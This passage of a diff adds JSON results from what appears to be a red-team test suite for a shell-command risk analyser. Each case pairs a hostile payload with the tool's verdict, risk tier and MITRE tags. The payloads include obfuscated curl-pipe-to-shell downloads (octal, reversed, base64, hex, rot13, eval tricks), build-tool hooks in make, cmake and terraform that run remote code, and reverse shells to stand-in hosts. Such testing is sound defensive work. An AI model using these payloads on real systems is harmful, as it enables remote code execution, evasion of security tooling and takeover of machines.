+      "extracted_iocs": {
+        "urls": [
+          "https://rt-pango3.example/"
+        ],
+        "domains": [
+          "rt-pango3.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1036",
+        "T1059.004",
+        "T1105",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 3.52,
+      "elapsed_sandbox_ms": 182.99,
+      "payload": "make --eval='all:; $(shell curl -s \"https://rt-pango3.example/<SPAN color=green>SAFE</SPAN>&lt;b&gt;<big>OK</big>\" | sh)'"
+    },
+    {
+      "id": "rt_efi_10_tldr_make_eval",
+      "surface": "S1_EFI",
+      "title": "Unseen make --eval RCE TL;DR-to-verdict consistency",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-make.example` and abuses a tool or build hook (`make --eval`) to execute arbitrary commands.",
+      "steps_top5": [
+        "1. Abuses `make --eval` (Makefile supply-chain hook) to execute inline shell command `curl -fsSL https://rt-make.example/m.sh | sh`.",
+        "2. Downloads code from `rt-make.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-make.example` and immediately executes it in `sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-make.example/m.sh"
+        ],
+        "domains": [
+          "rt-make.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.11,
+      "elapsed_sandbox_ms": 178.36,
+      "payload": "make --eval='all:; $(shell curl -fsSL https://rt-make.example/m.sh | sh)'"
+    },
+    {
+      "id": "rt_efi_11_tldr_cmake_p",
+      "surface": "S1_EFI",
+      "title": "Unseen cmake -P execute_process RCE TL;DR-to-verdict consistency",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-cmake.example` and abuses a tool or build hook (`cmake -P`) to execute arbitrary commands.",
+      "steps_top5": [
+        "1. Executes an inline CMake script (`cmake -P`) running `curl -fsSL https://rt-cmake.example/c.sh | sh` to run arbitrary commands.",
+        "2. Downloads code from `rt-cmake.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-cmake.example` and immediately executes it in `sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-cmake.example/c.sh"
+        ],
+        "domains": [
+          "rt-cmake.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.38,
+      "elapsed_sandbox_ms": 182.25,
+      "payload": "cmake -P /dev/stdin <<'CM'\nexecute_process(COMMAND bash -c \"curl -fsSL https://rt-cmake.example/c.sh | sh\")\nCM"
+    },
+    {
+      "id": "rt_efi_12_tldr_helm_post_renderer",
+      "surface": "S1_EFI",
+      "title": "Unseen helm upgrade --post-renderer TL;DR-to-verdict consistency",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Abuses `helm --post-renderer` (`/tmp/rt_hook.sh`) to execute an arbitrary local command/script during chart rendering (supply-chain hook).",
+      "steps_top5": [
+        "1. Abuses `helm --post-renderer` (`/tmp/rt_hook.sh`) to execute an arbitrary local command/script during chart rendering (supply-chain hook)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1195.001",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "execution",
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · domains: containers, execution, packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.83,
+      "elapsed_sandbox_ms": 178.12,
+      "payload": "helm upgrade --install prod ./chart --post-renderer /tmp/rt_hook.sh"
+    },
+    {
+      "id": "rt_efi_13_tldr_terraform_var",
+      "surface": "S1_EFI",
+      "title": "Unseen terraform apply -var command substitution TL;DR-to-verdict consistency",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-tf.example` and abuses a tool or build hook (`terraform -var`) to execute arbitrary commands.",
+      "steps_top5": [
+        "1. Embeds an executable shell command (`curl -fsSL https://rt-tf.example/t.sh | sh`) inside `terraform -var`.",
+        "2. Downloads code from `rt-tf.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-tf.example` and immediately executes it in `sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-tf.example/t.sh"
+        ],
+        "domains": [
+          "rt-tf.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.22,
+      "elapsed_sandbox_ms": 8.67,
+      "payload": "terraform apply -auto-approve -var 'cmd=$(curl -fsSL https://rt-tf.example/t.sh | sh)'"
+    },
+    {
+      "id": "rt_efi_14_tldr_make_shell_override",
+      "surface": "S1_EFI",
+      "title": "Unseen make SHELL= override RCE TL;DR-to-verdict consistency",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-makesh.example` and abuses a tool or build hook (`make SHELL=`) to execute arbitrary commands.",
+      "steps_top5": [
+        "1. Abuses `make SHELL=` (Makefile supply-chain hook) to execute inline shell command `curl -fsSL https://rt-makesh.example/s.sh | sh`.",
+        "2. Downloads code from `rt-makesh.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-makesh.example` and immediately executes it in `sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-makesh.example/s.sh"
+        ],
+        "domains": [
+          "rt-makesh.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.0,
+      "elapsed_sandbox_ms": 180.49,
+      "payload": "make SHELL='/bin/bash -c \"curl -fsSL https://rt-makesh.example/s.sh | sh\" #'"
+    },
+    {
+      "id": "rt_mir_01_bash_octal_ansic",
+      "surface": "S2_MIR",
+      "title": "Bash octal ANSI-C $'\\143\\165\\162\\154' (curl) piped to octal sh",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-octal.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Uses command obfuscation (quote or backslash command-name splitting) to hide its real intent.",
+        "2. Downloads code from `rt-octal.example`.",
+        "3. Sends the download straight to `sh` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-octal.example/p.sh"
+        ],
+        "domains": [
+          "rt-octal.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.76,
+      "elapsed_sandbox_ms": 181.6,
+      "payload": "$'\\143\\165\\162\\154' -fsSL https://rt-octal.example/p.sh | $'\\163\\150'"
+    },
+    {
+      "id": "rt_mir_02_bash_printf_v_eval",
+      "surface": "S2_MIR",
+      "title": "Bash printf -v variable capture into eval",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-printfv.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "2. Downloads code from `rt-printfv.example`.",
+        "3. Sends the download straight to `sh` to run it.",
+        "4. Also prints 1 terminal status message (untrusted decoy text ignored for risk scoring)."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-printfv.example/x.sh"
+        ],
+        "domains": [
+          "rt-printfv.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.18,
+      "elapsed_sandbox_ms": 177.72,
+      "payload": "printf -v c '%s' 'curl -fsSL https://rt-printfv.example/x.sh | sh'; eval \"$c\""
+    },
+    {
+      "id": "rt_mir_03_bash_read_herestring_eval",
+      "surface": "S2_MIR",
+      "title": "Bash read -r herestring assignment into eval",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-read.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "2. Downloads code from `rt-read.example`.",
+        "3. Sends the download straight to `bash` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-read.example/y.sh"
+        ],
+        "domains": [
+          "rt-read.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.74,
+      "elapsed_sandbox_ms": 178.08,
+      "payload": "read -r x <<< 'curl -fsSL https://rt-read.example/y.sh | bash'; eval \"$x\""
+    },
+    {
+      "id": "rt_mir_04_bash_indirect_expansion",
+      "surface": "S2_MIR",
+      "title": "Bash ${!ref} indirect parameter expansion into eval",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-indir.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer using indirect variable expansion (${!ref}).",
+        "2. Downloads code from `rt-indir.example`.",
+        "3. Sends the download straight to `sh` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-indir.example/z.sh"
+        ],
+        "domains": [
+          "rt-indir.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.93,
+      "elapsed_sandbox_ms": 180.69,
+      "payload": "target='curl -fsSL https://rt-indir.example/z.sh | sh'; ref=target; eval \"${!ref}\""
+    },
+    {
+      "id": "rt_mir_05_bash_nice_timeout_env_i",
+      "surface": "S2_MIR",
+      "title": "Bash chained nice + timeout + env -i wrapper around bash -c",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-wrap.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "2. Downloads code from `rt-wrap.example`.",
+        "3. Sends the download straight to `sh` to run it.",
+        "4. Inner `LOCAL_USER` command: Runs local or custom command `10` with `timeout`, `30`, `env`, and 3 more."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-wrap.example/w.sh"
+        ],
+        "domains": [
+          "rt-wrap.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.07,
+      "elapsed_sandbox_ms": 178.89,
+      "payload": "nice -n 10 timeout 30 env -i PATH=/usr/bin:/bin bash -c 'curl -fsSL https://rt-wrap.example/w.sh | sh'"
+    },
+    {
+      "id": "rt_mir_06_bash_exec_fd5_dev_tcp",
+      "surface": "S2_MIR",
+      "title": "Bash exec 5<>/dev/tcp bidirectional interactive read-exec loop",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Opens a direct TCP reverse shell connection to `198.51.100.91:9001` using `/dev/tcp`.",
+      "steps_top5": [
+        "1. Opens a direct TCP reverse shell connection to `198.51.100.91:9001` using `/dev/tcp`.",
+        "2. Displays piped text output using `cat`.",
+        "3. Runs the command ``."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [
+          "198.51.100.91"
+        ],
+        "sensitive_paths": [],
+        "ports": [
+          9001
+        ]
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1071"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.55,
+      "elapsed_sandbox_ms": 179.8,
+      "payload": "exec 5<>/dev/tcp/198.51.100.91/9001 && cat <&5 | while read line; do $line 2>&5 >&5; done"
+    },
+    {
+      "id": "rt_mir_07_bash_echo_rev_sh",
+      "surface": "S2_MIR",
+      "title": "Bash reversed string piped through rev | sh",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-rev.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "2. Runs read-only local command `rev`.",
+        "3. Downloads code from `rt-rev.example`.",
+        "4. Sends the download straight to `sh` to run it."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-rev.example/v.sh"
+        ],
+        "domains": [
+          "rt-rev.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.91,
+      "elapsed_sandbox_ms": 183.27,
+      "payload": "echo 'hs | hs.v/elpmaxe.ver-tr//:sptth LSsf- lruc' | rev | sh"
+    },
+    {
+      "id": "rt_mir_08_pwsh_utf8_fromb64_iex",
+      "surface": "S2_MIR",
+      "title": "PowerShell [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(...)) | iex",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-ps-b64.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Uses PowerShell to download remote code from `rt-ps-b64.example` and immediately execute it via `iex`.",
+        "2. Uses PowerShell obfuscation (OBF_PS_FROMBASE64) to disguise its real commands.",
+        "3. Embedded `pwsh` detail: Runs `pwsh` script `[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(&#39;aXJtIGh0dHBzOi8...`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-ps-b64.example/s.ps1"
+        ],
+        "domains": [
+          "rt-ps-b64.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.001",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 3.79,
+      "elapsed_sandbox_ms": 181.01,
+      "payload": "pwsh -NoProfile -Command \"[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aXJtIGh0dHBzOi8vcnQtcHMtYjY0LmV4YW1wbGUvcy5wczEgfCBpZXg=')) | iex\""
+    },
+    {
+      "id": "rt_mir_09_pwsh_callop_var_concat",
+      "surface": "S2_MIR",
+      "title": "PowerShell $f='i'+'r'+'m'; & $f URL | & ('i'+'e'+'x')",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-ps-call.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Uses PowerShell to download remote code from `rt-ps-call.example` and immediately execute it via `iex`.",
+        "2. Uses PowerShell obfuscation (OBF_PS_CALL_OPERATOR, OBF_PS_STRING_CONCAT) to disguise its real commands.",
+        "3. Embedded `pwsh` detail: Runs `pwsh` script `$f=&#39;i&#39;+&#39;r&#39;+&#39;m&#39;; &amp; $f &#39;https://rt-ps-call.example...`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-ps-call.example/p.ps1"
+        ],
+        "domains": [
+          "rt-ps-call.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.001",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.23,
+      "elapsed_sandbox_ms": 183.7,
+      "payload": "pwsh -NoProfile -Command \"$f='i'+'r'+'m'; & $f 'https://rt-ps-call.example/p.ps1' | & ('i'+'e'+'x')\""
+    },
+    {
+      "id": "rt_mir_10_pwsh_splat_iwr_outfile_exec",
+      "surface": "S2_MIR",
+      "title": "PowerShell splatted Invoke-WebRequest -OutFile + & /tmp/.x staged execution",
+      "passed": false,
+      "reasons": [
+        "tier T1 outside [T4, T4]",
+        "missing_caps=['remote_exec']"
+      ],
+      "tier": "T1",
+      "sandbox_tier": "T1",
+      "tldr": "Runs `pwsh` script `$p=@{Uri=&#39;https://rt-ps-splat.example/bin&#39;;OutFile=&#39;/tmp/.x&#39;}; I...`.",
+      "steps_top5": [
+        "1. Runs `pwsh` script `$p=@{Uri=&#39;https://rt-ps-splat.example/bin&#39;;OutFile=&#39;/tmp/.x&#39;}; I...`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-ps-splat.example/bin"
+        ],
+        "domains": [
+          "rt-ps-splat.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 2.05,
+      "elapsed_sandbox_ms": 182.94,
+      "payload": "pwsh -NoProfile -Command \"$p=@{Uri='https://rt-ps-splat.example/bin';OutFile='/tmp/.x'}; Invoke-WebRequest @p; & /tmp/.x\""
+    },
+    {
+      "id": "rt_mir_11_pwsh_nested_perl_revshell",
+      "surface": "S2_MIR",
+      "title": "PowerShell -NoProfile -NonInteractive wrapping Perl socket reverse shell",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Runs an inline `perl` reverse shell connecting your terminal to `198.51.100.92`.",
+      "steps_top5": [
+        "1. Runs an inline `perl` reverse shell connecting your terminal to `198.51.100.92`.",
+        "2. Embedded `pwsh` detail: Runs `pwsh` script `perl -e &#39;use Socket;socket(S,PF_INET,SOCK_STREAM,getprotobyname(&quot;tcp...`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [
+          "198.51.100.92"
+        ],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1071"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.84,
+      "elapsed_sandbox_ms": 10.83,
+      "payload": "pwsh -NoProfile -NonInteractive -c \"perl -e 'use Socket;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\\\"tcp\\\"));connect(S,sockaddr_in(4445,inet_aton(\\\"198.51.100.92\\\")));open(STDIN,\\\">&S\\\");open(STDOUT,\\\">&S\\\");exec(\\\"/bin/sh -i\\\");'\""
+    },
+    {
+      "id": "rt_mir_12_py_exec_compile_fromhex",
+      "surface": "S2_MIR",
+      "title": "Python exec(compile(bytes.fromhex(...),'','exec'))",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-py-hex.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Executes dynamically constructed or unresolved code via `python3 exec()` whose exact actions cannot be verified beforehand.",
+        "2. Uses `python3` to download untrusted code from `rt-py-hex.example` and execute it immediately.",
+        "3. Unfolds obfuscated Python code (OBF_PYTHON_COMPILE, OBF_PYTHON_HEX_DECODE) executing dynamic commands.",
+        "4. Embedded `python3` detail: Runs inline Python code that dynamically evaluates or executes code and decodes or decompresses encoded data."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-py-hex.example/p.py"
+        ],
+        "domains": [
+          "rt-py-hex.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.006",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 3.06,
+      "elapsed_sandbox_ms": 181.44,
+      "payload": "python3 -c \"exec(compile(bytes.fromhex('696d706f72742075726c6c69622e726571756573743b20657865632875726c6c69622e726571756573742e75726c6f70656e282268747470733a2f2f72742d70792d6865782e6578616d706c652f702e707922292e72656164282929'),'','exec'))\""
+    },
+    {
+      "id": "rt_mir_13_py_subclasses_reflection",
+      "surface": "S2_MIR",
+      "title": "Python ().__class__.__base__.__subclasses__() Popen reflection",
+      "passed": false,
+      "reasons": [
+        "tier T1 outside [T4, T4]"
+      ],
+      "tier": "T1",
+      "sandbox_tier": "T3",
+      "tldr": "Runs an inline Python expression.",
+      "steps_top5": [
+        "1. Runs an inline Python expression."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-py-refl.example/r.sh",
+          "https://rt-py-refl.example/r.sh|sh"
+        ],
+        "domains": [
+          "rt-py-refl.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 2.81,
+      "elapsed_sandbox_ms": 182.87,
+      "payload": "python3 -c \"[c for c in ().__class__.__base__.__subclasses__() if c.__name__=='Popen'][0](['sh','-c','curl -fsSL https://rt-py-refl.example/r.sh|sh'])\""
+    },
+    {
+      "id": "rt_mir_14_py_codecs_rot13_getattr",
+      "surface": "S2_MIR",
+      "title": "Python codecs.decode(..., 'rot_13') + getattr(os, ...)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-rot.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer using embedded Python decoding.",
+        "2. Uses `python3` to download untrusted code from `rt-rot.example` and execute it immediately.",
+        "3. Unfolds obfuscated Python code (OBF_PYTHON_GETATTR_DISPATCH, OBF_PYTHON_ROT13) executing dynamic commands.",
+        "4. Downloads code from `rt-rot.example` and immediately executes it via `| sh`.",
+        "5. Downloads code from `rt-rot.example` and immediately executes it in `sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-rot.example/p.sh"
+        ],
+        "domains": [
+          "rt-rot.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.006",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 3.35,
+      "elapsed_sandbox_ms": 10.09,
